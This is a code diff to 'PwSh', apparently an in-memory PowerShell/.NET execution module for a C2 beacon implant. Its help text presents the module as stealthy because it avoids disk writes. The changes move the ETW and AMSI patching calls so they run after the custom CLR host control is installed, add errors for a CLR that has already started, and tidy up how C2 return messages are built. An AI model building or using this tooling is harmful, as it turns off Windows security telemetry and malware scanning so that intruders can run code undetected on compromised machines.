@@ -182,8 +182,8 @@ std::string PwSh::getInfo()
     info += "  - Assemblies are kept in memory and can be reused without reloading.\n";
     info += "  - Ensure the correct type and method names are specified when using custom DLLs.\n";
     info += "  - This module avoids writing files to disk, enhancing stealth.\n";
-    info += "  - If you run 'init' in a process with an incompatible CLR/AppDomain already loaded,\n";
-    info += "    initialize PwSh from a fresh beacon process or a process without that CLR context.\n";
+    info += "  - PwSh must install its host control before the CLR starts in the beacon process.\n";
+    info += "    Run 'pwSh init' on a fresh beacon before other in-process .NET modules.\n";
 #endif
     return info;
 }
@@ -377,6 +377,8 @@ int PwSh::init(std::vector<std::string> &splitedCmd, C2Message &c2Message)
 #define ERROR_INIT_CLR_6 6
 #define ERROR_INIT_CLR_7 7
 #define ERROR_INIT_CLR_8 8
+#define ERROR_INIT_CLR_ALREADY_STARTED 9
+#define ERROR_INIT_CLR_HOST_CONTROL 10
 
 #define ERROR_LOAD_ASSEMLBY_1 11
 #define ERROR_LOAD_ASSEMLBY_2 12
@@ -407,6 +409,8 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
 #elif _WIN32
 
     string cmd = c2Message.cmd();
+    c2RetMessage.set_instruction(c2Message.instruction());
+    c2RetMessage.set_cmd(cmd);
 
     int ret=0;
     if(m_firstRun)
@@ -414,7 +418,6 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
         ret = initCLR();
         if(ret!=0)
         {
-            c2RetMessage.set_instruction(c2RetMessage.instruction());
             c2RetMessage.set_errorCode(ret);
             return -1;
         }
@@ -429,7 +432,6 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
         ret = loadAssembly(c2Message.data(), type);
         if(ret!=0)
         {
-            c2RetMessage.set_instruction(c2RetMessage.instruction());
             c2RetMessage.set_errorCode(ret);
             return -1;
         }
@@ -445,12 +447,10 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
         ret = invokeMethodDll(argument, result);
         if(ret!=0)
         {
-            c2RetMessage.set_instruction(c2RetMessage.instruction());
             c2RetMessage.set_errorCode(ret);
             return -1;
         }
 
-        c2RetMessage.set_instruction(c2RetMessage.instruction());
         c2RetMessage.set_cmd(cmd);
         c2RetMessage.set_returnvalue(result);
     }
@@ -462,12 +462,10 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
         ret = invokeMethodDll(argument, result);
         if(ret!=0)
         {
-            c2RetMessage.set_instruction(c2RetMessage.instruction());
             c2RetMessage.set_errorCode(ret);
             return -1;
         }
 
-        c2RetMessage.set_instruction(c2RetMessage.instruction());
         c2RetMessage.set_cmd(cmd);
         c2RetMessage.set_returnvalue(result);
     }
@@ -479,18 +477,17 @@ int PwSh::process(C2Message &c2Message, C2Message &c2RetMessage)
         ret = invokeMethodDll(argument, result);
         if(ret!=0)
         {
-            c2RetMessage.set_instruction(c2RetMessage.instruction());
             c2RetMessage.set_errorCode(ret);
             return -1;
         }
 
-        c2RetMessage.set_instruction(c2RetMessage.instruction());
         c2RetMessage.set_cmd(cmd);
         c2RetMessage.set_returnvalue(result);
     }
 
 #endif
 
+    c2RetMessage.set_errorCode(0);
     return 0;
 }
 
@@ -520,12 +517,6 @@ static const GUID xCLSID_ICLRRuntimeHost = { 0x90F1A06E, 0x7712, 0x4762, {0x86, 
 // https://github.com/fortra/No-Consolation/blob/main/source/console.c
 int PwSh::initCLR()
 {
-    // Patch EtwEventWrite
-    patchEtw();
-
-    // Patch AMSI
-    patchAmsiPowershell();
-
     HMODULE hMscoree = LoadLibrary("mscoree.dll");
 
     //
@@ -552,7 +543,19 @@ int PwSh::initCLR()
         return ERROR_INIT_CLR_4;
     
     m_pCustomHostControl = new MyHostControl();
-    m_pClrRuntimeHost->SetHostControl(m_pCustomHostControl);
+    hr = m_pClrRuntimeHost->SetHostControl(m_pCustomHostControl);
+    if (FAILED(hr))
+    {
+        BOOL started = FALSE;
+        DWORD startupFlags = 0;
+        if (SUCCEEDED(m_pRuntimeInfo->IsStarted(&started, &startupFlags)) && started)
+            return ERROR_INIT_CLR_ALREADY_STARTED;
+        return ERROR_INIT_CLR_HOST_CONTROL;
+    }
+
+    // Apply the runtime patches only after the host control has been accepted.
+    patchEtw();
+    patchAmsiPowershell();
 
     // start the CLR
     hr = m_pClrRuntimeHost->Start();
@@ -945,13 +948,17 @@ int PwSh::errorCodeToMsg(const C2Message &c2RetMessage, std::string& errorMsg)
             errorMsg = "Failed: CorHost - GetDefaultDomain";
         else if(errorCode==ERROR_INIT_CLR_8)
             errorMsg = "Failed: AppDomainThunk - QueryInterface";
+        else if(errorCode==ERROR_INIT_CLR_ALREADY_STARTED)
+            errorMsg = "Failed: CLR is already started in this beacon process. PwSh cannot install its host control; initialize PwSh on a fresh beacon before other in-process .NET modules.";
+        else if(errorCode==ERROR_INIT_CLR_HOST_CONTROL)
+            errorMsg = "Failed: ClrRuntimeHost - SetHostControl";
         
         else if(errorCode==ERROR_LOAD_ASSEMLBY_1)
             errorMsg = "Failed: IdentityManagerProc";
         else if(errorCode==ERROR_LOAD_ASSEMLBY_2)
             errorMsg = "Failed: IdentityMnaager - GetBindingIdentityFromStream";
         else if(errorCode==ERROR_LOAD_ASSEMLBY_3)
-            errorMsg = "Failed: PwSh runner assembly could not be loaded in the current CLR AppDomain. This usually means the beacon process already has an incompatible CLR/AppDomain context; retry from a fresh beacon process or a process without an existing conflicting CLR. Original stage: DefaultAppDomain - Load_2";
+            errorMsg = "Failed: PwSh runner assembly could not be loaded in the current CLR AppDomain (DefaultAppDomain - Load_2). Check the runner assembly and its dependencies.";
         else if(errorCode==ERROR_LOAD_ASSEMLBY_4)
             errorMsg = "Failed: DefaultAppDomain - Load_3";
         else if(errorCode==ERROR_LOAD_ASSEMLBY_5)
